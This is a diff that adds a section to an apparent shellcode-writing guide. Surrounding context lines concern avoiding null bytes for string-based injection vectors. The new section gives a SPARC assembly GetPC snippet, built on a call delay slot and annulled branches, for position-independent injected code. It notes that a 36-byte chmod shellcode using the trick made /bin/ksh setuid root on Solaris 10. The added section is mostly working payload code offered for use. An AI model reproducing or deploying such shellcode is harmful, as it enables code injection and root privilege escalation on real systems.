@@ -195,3 +195,21 @@ Many injection vectors are string-based (strcpy, WriteFile) and stop at null byt
 | `MOV RAX, 0x...0000...` (zero MSBs) | Use `MOV EAX, imm32` (zero-extends) |
 
 Validate with: `objdump -d stub.o | grep -E ' 00 '`.
+
+---
+
+## 8. Delay-Slot GetPC (SPARC, no CALL-POP)
+
+`call` writes its own address to `%o7` and its delay slot (the next instruction) runs before the transfer; `bn,a` is never taken and its annul bit skips the delay slot, so three instructions give a PC-relative base:
+
+```asm
+sc:
+    sub   %g0, 1, %o1      ! any setup before the GetPC
+    bn,a  sc               ! never taken, annulled: skips the next instruction
+    bn,a  sc+4             ! target of the call; never taken, annulled: skips the call again
+    call  sc+8             ! %o7 = address of this call; its delay slot runs first
+    add   %o7, 0x14, %o0   ! delay slot: %o0 = call address + 0x14 = the trailing string
+    clr   [%o0 + 4]        ! NUL-terminate it in place
+```
+
+Order: `sub`, first `bn,a`, `call`, its delay slot `add`, then the call lands on the second `bn,a`, which skips the `call` and falls into `add` again and onward. One demonstration on Solaris 10: a 36-byte `chmod` shellcode built on this turned `/bin/ksh` setuid root.
